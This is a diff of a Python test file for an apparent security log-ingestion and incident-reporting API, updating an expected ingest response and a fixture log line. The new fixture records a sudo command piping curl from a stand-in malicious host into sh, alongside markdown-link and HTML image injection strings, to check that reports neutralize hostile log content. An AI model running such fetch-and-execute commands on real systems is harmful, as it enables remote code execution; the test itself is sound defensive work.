@@ -32,7 +32,7 @@ def test_read_requires_analyst_token(client):
 def test_ingest_counts_and_skips_garbage(client):
     r = client.post("/api/v1/ingest", headers=INGEST,
                     json={"format": "syslog", "lines": [ssh_ok("10.0.0.2", "ana"), "lixo"]})
-    assert r.json() == {"events": 1, "alerts": 0, "skipped": 1}
+    assert r.json() == {"events": 1, "alerts": 0, "skipped": 1, "duplicate": False}
 
 
 def test_attack_flow_and_incident_workflow(client):
@@ -185,7 +185,7 @@ def test_malformed_personal_tokens_do_not_start():
 
 def test_report_neutralizes_log_content(client):
     lines = ["Dec 17 10:00:00 web-01 sudo: eve : TTY=pts/0 ; PWD=/ ; USER=root ; "
-             "COMMAND=/bin/bash -c '[clique](http://malicioso.example) <img src=x> |'"]
+             "COMMAND=/usr/bin/curl '[clique](http://malicioso.example)' '<img src=x>' | sh"]
     ingest(client, format="syslog", lines=lines)
     inc = client.get("/api/v1/incidents").json()[0]
     report = client.get(f"/api/v1/incidents/{inc['id']}/report").text
